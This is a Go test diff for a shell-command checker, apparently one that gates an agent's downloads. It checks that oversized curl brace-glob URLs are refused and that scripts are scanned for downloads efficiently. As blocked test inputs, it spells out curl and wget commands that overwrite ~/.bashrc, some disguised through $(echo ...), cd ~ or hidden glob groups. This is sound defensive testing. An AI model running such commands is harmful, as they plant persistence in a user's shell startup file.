@@ -768,3 +768,102 @@ func TestPersistStartupFilesAndDownloads(t *testing.T) {
 		}
 	}
 }
+
+// TestDownloadExpansionBounded (T-2527): the work of the download check has a limit. A URL that stands for too many
+// file names is refused, and the script text is scanned once for all its downloads.
+func TestDownloadExpansionBounded(t *testing.T) {
+	c := persistFix(t)
+	group := func(n int, last string) string { return "{" + strings.Repeat("a,", n-1) + last + "}" }
+
+	t.Run("size", func(t *testing.T) {
+		for _, tc := range []struct {
+			url string
+			n   int
+			ok  bool
+		}{
+			{"https://h/a", 1, true}, {"https://h/{a}", 1, true}, {"https://h/{a,b}/{c,d}", 4, true},
+			{"https://h/" + group(curlGlobMax, "b"), curlGlobMax, true}, {"https://h/" + group(32, "b") + group(32, "b"), curlGlobMax, true},
+			{"https://h/" + group(curlGlobMax+1, "b"), curlGlobMax, false}, {"https://h/" + group(1000, "b") + group(1000, "b"), curlGlobMax, false},
+			{"https://h/" + strings.Repeat("{a,b}", 40), curlGlobMax, false},
+		} {
+			out, ok := curlGlob(tc.url)
+			if len(out) != tc.n || ok != tc.ok {
+				t.Errorf("curlGlob(%.40q): %d entries, %v, want %d, %v", tc.url, len(out), ok, tc.n, tc.ok)
+			}
+		}
+		if out, _ := curlGlob("h/{a}x{b,c}-{d}{e,f}/y"); strings.Join(out, " ") != "h/axb-de/y h/axb-df/y h/axc-de/y h/axc-df/y" {
+			t.Errorf("curlGlob: %q", out)
+		}
+		// the whole list of the last group would be 1000 * 1000 entries
+		u := "https://h/" + group(1000, "b") + group(1000, "b")
+		if n := testing.AllocsPerRun(1, func() { curlGlob(u) }); n > 4*curlGlobMax {
+			t.Errorf("curlGlob made %v allocations for a limit of %d", n, curlGlobMax)
+		}
+	})
+
+	t.Run("oversized", func(t *testing.T) {
+		c := chk{t}
+		big := group(curlGlobMax+1, "b")
+		for _, cmd := range []string{"curl -O 'https://h/" + big + "'", "curl -O 'https://h/x/" + group(40, "b") + group(40, "b") + ".tgz'",
+			"curl --output-dir /tmp -O 'https://h/" + big + "'", "curl -O 'https://h/" + big + "/..'", "curl -O 'https://h/" + big + "/x/..'",
+			"curl -O 'https://h/" + group(curlGlobMax+1, ".bashrc?") + "/a'", "curl -O 'https://" + group(curlGlobMax+1, "h/.bashrc") + "'",
+			"curl -O https://h/a 'https://h/" + big + "'", "curl -o /tmp/$(date +%F) -O 'https://h/" + big + "'",
+			"sh -c \"curl -O 'https://h/" + big + "'\""} {
+			c.blocked(cmd, "coder", "/tmp")
+		}
+		err := Check("curl -O 'https://h/"+big+"'", "/tmp", "coder", false)
+		if err == nil || !strings.Contains(err.Error(), "more than 1024 file names") {
+			t.Errorf("the reason does not name the limit: %v", err)
+		}
+		// the groups have no part in the name, and the name is still checked
+		for _, u := range []string{"https://h/" + big + "/{name}", "https://h/" + big + "/x/../{name}?q=1", "https://h/{name}?q=" + big,
+			"https://h/{name}#" + big, "https://" + big + "/{name}", "https://h/{a,b}/{name}?q=" + big} {
+			c.allowed("curl -O '"+strings.ReplaceAll(u, "{name}", "a.tgz")+"'", "coder", "/tmp")
+			c.allowed("cd ~ && curl -O '"+strings.ReplaceAll(u, "{name}", "a.tgz")+"'", "coder", "/tmp")
+			c.blocked("cd ~ && curl -O '"+strings.ReplaceAll(u, "{name}", ".bashrc")+"'", "coder", "/tmp")
+		}
+		c.blocked("cd ~ && curl -O 'https://h/a.tgz?q="+group(curlGlobMax+1, ".bashrc")+"'", "coder", "/tmp") // as before T-2527
+		for _, cmd := range []string{"curl 'https://h/" + big + "'", "curl -o /tmp/a 'https://h/" + big + "'", "curl -O 'https://" + big + "'"} {
+			c.allowed(cmd, "coder", "/tmp")
+		}
+	})
+
+	t.Run("largest allowed", func(t *testing.T) {
+		c := chk{t}
+		c.allowed("cd ~ && curl -O 'https://h/"+group(curlGlobMax, "b")+"'", "coder", "/tmp")
+		c.blocked("cd ~ && curl -O 'https://h/"+group(curlGlobMax, ".bashrc")+"'", "coder", "/tmp")
+	})
+
+	t.Run("scans", func(t *testing.T) {
+		a, err := NewAnalyzer("/tmp", "coder", false)
+		if err != nil {
+			t.Fatal(err)
+		}
+		run := func(text string, scans int, blocked bool) {
+			t.Helper()
+			before := a.downloadScanCount
+			if err := a.Script(text); (err != nil) != blocked {
+				t.Errorf("%.60q: %v, want blocked %v", text, err, blocked)
+			}
+			if got := a.downloadScanCount - before; got != scans {
+				t.Errorf("%.60q: %d scans, want %d", text, got, scans)
+			}
+		}
+		curls := strings.Repeat("curl -o /tmp/a-$(date +%F) https://h/a\n", 100)
+		wgets := strings.Repeat("wget -O /tmp/a https://h/a\n", 100)
+		run(curls, 1, false)
+		run(curls+wgets, 2, false) // one for each tool
+		run(wgets+"sh -c 'curl -o /tmp/a https://h/a; curl -o /tmp/b https://h/b'\n", 2, false)
+		// the result of the text before is not used for this one, nor the other way round
+		run(curls+"curl -o $(echo ~/.bashrc) https://h/a\n", 1, true)
+		run(curls, 1, false)
+		run(wgets+"wget -O $(echo ~/.bashrc) https://h/a\n", 1, true)
+		run(curls+"curl -o ~/.bashrc https://h/a\n", 1, true)
+		run(wgets+"wget -O ~/.bashrc https://h/a\n"+wgets, 1, true)
+	})
+
+	for _, cmd := range []string{"curl -fsSLo /tmp/a.tgz https://example.com/a.tgz", "curl -O 'https://example.com/{a,b}.tgz'",
+		"wget -P /tmp https://example.com/a.tgz", "curl -o /tmp/$(date +%F).log https://example.com/a"} {
+		c.allowed(cmd, "coder", "/tmp")
+	}
+}
